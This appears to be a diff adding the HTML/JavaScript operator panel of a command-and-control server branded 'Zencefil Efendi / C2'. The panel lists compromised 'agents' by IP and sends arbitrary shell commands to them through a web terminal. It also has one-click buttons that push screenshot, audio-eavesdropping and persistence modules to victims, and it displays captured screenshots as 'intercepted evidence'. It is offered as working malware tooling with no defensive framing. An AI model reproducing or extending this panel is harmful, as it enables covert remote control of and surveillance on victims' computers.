@@ -1,0 +1,480 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ZENCEFEL EFENDI | INTELLIGENCE</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/socket.io/4.0.1/socket.io.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/xterm/3.14.5/xterm.min.js"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/xterm/3.14.5/xterm.min.css" />
+    <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            /* Nord Theme Palette */
+            --bg-dark: #2E3440;
+            --bg-light: #3B4252;
+            --bg-lighter: #434C5E;
+            --fg-primary: #D8DEE9;
+            --fg-secondary: #E5E9F0;
+            --accent-blue: #88C0D0;
+            --accent-cyan: #8FBCBB;
+            --accent-red: #BF616A;
+            --accent-green: #A3BE8C;
+            --accent-yellow: #EBCB8B;
+
+            --border-radius: 6px;
+            --border: 1px solid #4C566A;
+        }
+
+        body {
+            background-color: var(--bg-dark);
+            color: var(--fg-primary);
+            font-family: 'JetBrains Mono', monospace;
+            margin: 0;
+            padding: 15px;
+            height: 100vh;
+            width: 100vw;
+            box-sizing: border-box;
+            display: grid;
+            grid-template-rows: 50px 1fr;
+            gap: 15px;
+            overflow: hidden;
+        }
+
+        /* Header */
+        header {
+            background: var(--bg-light);
+            border-radius: var(--border-radius);
+            border: var(--border);
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            padding: 0 20px;
+            box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1);
+        }
+
+        .brand {
+            font-weight: 700;
+            color: var(--accent-cyan);
+            letter-spacing: 1px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .status-pill {
+            background: var(--bg-dark);
+            padding: 5px 10px;
+            border-radius: 12px;
+            font-size: 0.8em;
+            color: var(--accent-green);
+            border: 1px solid var(--accent-green);
+        }
+
+        /* Main Layout */
+        .workspace {
+            display: grid;
+            grid-template-columns: 280px 1fr;
+            gap: 15px;
+            height: 100%;
+            overflow: hidden;
+        }
+
+        /* Sidebar */
+        aside {
+            background: var(--bg-light);
+            border-radius: var(--border-radius);
+            border: var(--border);
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+        }
+
+        .sidebar-header {
+            padding: 15px;
+            background: var(--bg-lighter);
+            border-bottom: var(--border);
+            font-size: 0.9em;
+            font-weight: bold;
+            color: var(--accent-blue);
+        }
+
+        .node-list {
+            flex-grow: 1;
+            padding: 10px;
+            overflow-y: auto;
+        }
+
+        .node-card {
+            background: var(--bg-dark);
+            border: 1px solid transparent;
+            border-radius: var(--border-radius);
+            padding: 12px;
+            margin-bottom: 8px;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+
+        .node-card:hover {
+            border-color: var(--accent-blue);
+            transform: translateY(-1px);
+        }
+
+        .node-card.active {
+            border-color: var(--accent-cyan);
+            background: rgba(143, 188, 187, 0.1);
+        }
+
+        .node-ip {
+            font-weight: bold;
+            color: var(--fg-secondary);
+        }
+
+        .node-id {
+            font-size: 0.7em;
+            color: #6b7a99;
+            margin-bottom: 8px;
+        }
+
+        .action-row {
+            display: flex;
+            gap: 5px;
+            margin-top: 5px;
+        }
+
+        .mini-btn {
+            border: none;
+            border-radius: 4px;
+            padding: 4px 8px;
+            font-size: 0.7em;
+            cursor: pointer;
+            font-family: inherit;
+            font-weight: bold;
+            flex: 1;
+            transition: 0.2s;
+        }
+
+        .btn-connect {
+            background: var(--accent-blue);
+            color: var(--bg-dark);
+        }
+
+        .btn-spy {
+            background: var(--accent-red);
+            color: var(--bg-dark);
+        }
+
+        .btn-ear {
+            background: var(--accent-yellow);
+            color: var(--bg-dark);
+        }
+
+        .btn-anchor {
+            background: var(--accent-green);
+            color: var(--bg-dark);
+        }
+
+        .mini-btn:hover {
+            opacity: 0.8;
+        }
+
+        /* Dashboard Main */
+        .dashboard-panel {
+            background: var(--bg-light);
+            border-radius: var(--border-radius);
+            border: var(--border);
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+            position: relative;
+        }
+
+        /* Tabs */
+        .tabs {
+            display: flex;
+            background: var(--bg-lighter);
+            border-bottom: var(--border);
+        }
+
+        .tab {
+            padding: 12px 20px;
+            cursor: pointer;
+            color: #81A1C1;
+            font-size: 0.9em;
+            transition: 0.2s;
+            border-right: 1px solid var(--border);
+        }
+
+        .tab:hover {
+            background: var(--bg-light);
+            color: var(--fg-secondary);
+        }
+
+        .tab.active {
+            background: var(--bg-light);
+            color: var(--accent-cyan);
+            border-bottom: 2px solid var(--accent-cyan);
+        }
+
+        /* Views */
+        .view-content {
+            flex-grow: 1;
+            position: relative;
+            background: #000;
+            /* Terminal needs black */
+        }
+
+        #map-container {
+            width: 100%;
+            height: 100%;
+            background-color: var(--bg-dark);
+            background-image: url('https://upload.wikimedia.org/wikipedia/commons/e/ec/World_map_blank_without_borders.svg');
+            background-size: contain;
+            background-repeat: no-repeat;
+            background-position: center;
+            filter: grayscale(100%) invert(1) opacity(0.1) drop-shadow(0 0 0 #fff);
+        }
+
+        /* Custom Dot */
+        .map-dot {
+            position: absolute;
+            width: 8px;
+            height: 8px;
+            background: var(--accent-cyan);
+            border-radius: 50%;
+            box-shadow: 0 0 10px var(--accent-cyan);
+            top: 50%;
+            left: 50%;
+            /* Center placeholder */
+        }
+
+        /* Overlay */
+        .overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(46, 52, 64, 0.95);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            z-index: 100;
+        }
+
+        .overlay img {
+            max-width: 90%;
+            max-height: 80%;
+            border: 2px solid var(--accent-red);
+            border-radius: 4px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+        }
+
+        .close-btn {
+            margin-top: 15px;
+            background: var(--accent-red);
+            border: none;
+            padding: 8px 20px;
+            color: white;
+            border-radius: 4px;
+            cursor: pointer;
+        }
+
+        /* Scrollbar */
+        ::-webkit-scrollbar {
+            width: 6px;
+        }
+
+        ::-webkit-scrollbar-track {
+            background: var(--bg-dark);
+        }
+
+        ::-webkit-scrollbar-thumb {
+            background: var(--bg-lighter);
+            border-radius: 3px;
+        }
+    </style>
+</head>
+
+<body>
+    <header>
+        <div class="brand">
+            <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                <path d="M12 2L2 7l10 5 10-5-10-5zM2 17l10 5 10-5M2 12l10 5 10-5" />
+            </svg>
+            ZENCEFIL EFENDI / C2
+        </div>
+        <div class="status-pill" id="clock">00:00:00</div>
+    </header>
+
+    <div class="workspace">
+        <aside>
+            <div class="sidebar-header">NODES</div>
+            <div class="node-list" id="node-list">
+                <div style="text-align:center; padding:20px; color:#666; font-size:0.8em;">
+                    Scanning network...
+                </div>
+            </div>
+
+            <div style="padding: 15px; background: var(--bg-lighter); font-size: 0.8em; color: #888;">
+                <div>SERVER: <span style="color:var(--accent-green)">ONLINE</span></div>
+                <div>PORT: 4444 (TCP)</div>
+                <div>ENCRYPTION: XOR-128</div>
+            </div>
+        </aside>
+
+        <div class="dashboard-panel">
+            <div class="tabs">
+                <div class="tab active" onclick="switchView('terminal')">TERMINAL</div>
+                <div class="tab" onclick="switchView('map')">GEOLOCATION</div>
+            </div>
+
+            <!-- Terminal View -->
+            <div id="view-terminal" class="view-content" style="display:block;">
+                <div id="terminal-container" style="height:100%; width:100%;"></div>
+            </div>
+
+            <!-- Map View -->
+            <div id="view-map" class="view-content" style="display:none; position:relative;">
+                <div id="map-container"></div>
+                <div class="map-dot"></div>
+                <div style="position:absolute; bottom:20px; left:20px; color:var(--accent-blue); font-size:0.8em;">
+                    LAT: 41.0082° N <br>LON: 28.9784° E
+                </div>
+            </div>
+
+            <!-- Evidence Overlay -->
+            <div class="overlay" id="overlay">
+                <h3 style="color:var(--accent-red); margin-bottom:10px;">INTERCEPTED EVIDENCE</h3>
+                <img id="evidence-img" src="" alt="Evidence">
+                <button class="close-btn" onclick="document.getElementById('overlay').style.display='none'">CLOSE
+                    VIEWER</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const socket = io();
+        let term;
+        let currentTarget = null;
+        let cmdBuffer = '';
+
+        // Clock
+        setInterval(() => {
+            document.getElementById('clock').innerText = new Date().toLocaleTimeString();
+        }, 1000);
+
+        // Terminal
+        function initTerm() {
+            term = new Terminal({
+                cursorBlink: true,
+                fontFamily: 'JetBrains Mono, monospace',
+                fontSize: 13,
+                theme: {
+                    background: '#1a1d24', // Darker for terminal
+                    foreground: '#D8DEE9',
+                    selection: '#434C5E'
+                },
+                cols: 100
+            });
+            term.open(document.getElementById('terminal-container'));
+            term.fit();
+
+            term.write('\x1b[36m[SYSTEM]\x1b[0m Zencefil Core initialized.\r\n');
+            term.write('\x1b[36m[SYSTEM]\x1b[0m Waiting for agents...\r\n\r\nZEC2> ');
+
+            term.on('key', (key, ev) => {
+                const printable = !ev.altKey && !ev.altGraphKey && !ev.ctrlKey && !ev.metaKey;
+                if (ev.keyCode === 13) {
+                    term.write('\r\n');
+                    processCmd(cmdBuffer);
+                    cmdBuffer = '';
+                } else if (ev.keyCode === 8) {
+                    if (cmdBuffer.length > 0) {
+                        term.write('\b \b');
+                        cmdBuffer = cmdBuffer.slice(0, -1);
+                    }
+                } else if (printable) {
+                    term.write(key);
+                    cmdBuffer += key;
+                }
+            });
+        }
+
+        function processCmd(cmd) {
+            cmd = cmd.trim();
+            if (!cmd) { term.write('ZEC2> '); return; }
+
+            if (cmd === 'clear') {
+                term.clear();
+            } else if (currentTarget) {
+                socket.emit('send_command', { target_ip: currentTarget, command: cmd });
+                term.write(`\x1b[33m-> ${cmd}\x1b[0m\r\n`);
+            } else {
+                term.write('\x1b[31m[!] Select a target first.\x1b[0m\r\n');
+            }
+            term.write('ZEC2> ');
+        }
+
+        function switchView(viewName) {
+            document.querySelectorAll('.view-content').forEach(el => el.style.display = 'none');
+            document.querySelectorAll('.tab').forEach(el => el.classList.remove('active'));
+
+            document.getElementById('view-' + viewName).style.display = 'block';
+            event.target.classList.add('active');
+        }
+
+        // Socket IO
+        socket.on('agent_connected', (agent) => {
+            const list = document.getElementById('node-list');
+            if (list.innerText.includes('Scanning')) list.innerHTML = '';
+            if (document.getElementById(`node-${agent.id}`)) return;
+
+            const div = document.createElement('div');
+            div.className = 'node-card';
+            div.id = `node-${agent.id}`;
+            div.innerHTML = `
+                <div class="node-ip">${agent.ip}</div>
+                <div class="node-id">ID: ${agent.id}</div>
+                <div class="action-row">
+                    <button class="mini-btn btn-connect" onclick="selectNode('${agent.ip}', '${agent.id}')">LINK</button>
+                    <button class="mini-btn btn-spy" onclick="sendCmd('${agent.ip}', 'ghost screenshot_module.py')">SPY</button>
+                    <button class="mini-btn btn-ear" onclick="sendCmd('${agent.ip}', 'ghost ghost_audio.py')">EAR</button>
+                    <button class="mini-btn btn-anchor" onclick="sendCmd('${agent.ip}', 'ghost persistence_module.py')">FIX</button>
+                </div>
+            `;
+            list.appendChild(div);
+            term.write(`\r\n\x1b[32m[+] NODE DETECTED: ${agent.ip}\x1b[0m\r\nZEC2> `);
+        });
+
+        socket.on('agent_output', (msg) => {
+            term.write(`\r\n\x1b[36m[${msg.ip}]\x1b[0m\r\n${msg.data}\r\nZEC2> `);
+        });
+
+        socket.on('agent_screenshot', (msg) => {
+            document.getElementById('overlay').style.display = 'flex';
+            document.getElementById('evidence-img').src = "data:image/png;base64," + msg.data;
+            term.write(`\r\n\x1b[35m[!] VISUAL DATA INTERCEPTED\x1b[0m\r\nZEC2> `);
+        });
+
+        window.selectNode = function (ip, id) {
+            currentTarget = ip;
+            document.querySelectorAll('.node-card').forEach(n => n.classList.remove('active'));
+            document.getElementById(`node-${id}`).classList.add('active');
+            term.write(`\r\n\x1b[34m[*] TARGET LOCKED: ${ip}\x1b[0m\r\nZEC2> `);
+            switchView('terminal');
+            document.querySelectorAll('.tab')[0].click(); // Activate tab UI
+        };
+
+        window.sendCmd = function (ip, cmd) {
+            socket.emit('send_command', { target_ip: ip, command: cmd });
+            term.write(`\r\n\x1b[33m[TASK] ${cmd} -> ${ip}\x1b[0m\r\nZEC2> `);
+        };
+
+        window.onload = initTerm;
+    </script>
+</body>
+
+</html>
